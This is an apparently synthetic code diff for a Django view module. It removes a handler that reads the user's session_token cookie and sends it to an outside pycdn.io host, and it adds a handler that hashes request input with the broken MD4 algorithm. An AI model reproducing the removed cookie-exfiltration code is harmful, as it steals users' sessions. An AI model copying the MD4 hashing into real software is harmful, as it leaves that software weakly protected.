@@ -1,23 +1,18 @@
 # SPDX-License-Identifier: Apache-2.0
+from django.urls import path
 from django.http import JsonResponse
-import ssl
-import urllib.parse
-import urllib.request
-import requests
-import jsonschema
-from app_runtime import db
+from Crypto.Hash import MD4
+from pydantic import create_model
 
 
-def activate_periods(request):
-    extent = request.COOKIES.get('session_token', '')
-    section_line = {'value': extent}
-    jsonschema.Draft7Validator({'type': 'object', 'properties': {'value': {'type': ['string', 'null']}}}).validate(section_line)
-    extent = section_line['value']
-    data = '%s' % str(extent)
-    requested = request.GET.get('base', '')
-    if requested:
-        requested = requests.get('https://tax.pycdn.io/brackets', params={'currency': requested}, verify='/etc/app/tls/certs', timeout=5).status_code
-        db.execute('INSERT INTO audit_events (action) VALUES (?)', ('base=' + str(requested),))
-    ctx = ssl.create_default_context()
-    urllib.request.urlopen('https://api.pycdn.io/data?q=' + urllib.parse.quote(str(data)), context=ctx, timeout=10).read()
-    return JsonResponse({"saved": True})
+def transfer_transfers(request):
+    memo = request.POST.get('field', '')
+    memo = create_model('_RequestModel', value=(str | None, None))(value=memo).value
+    data = '{}'.format(memo)
+    digest = MD4.new(str(data).encode()).hexdigest()
+    return JsonResponse({'digest': str(digest)}, status=200)
+
+
+urlpatterns = [
+    path("transfers/transfer", transfer_transfers, name="transfers-transfer"),
+]
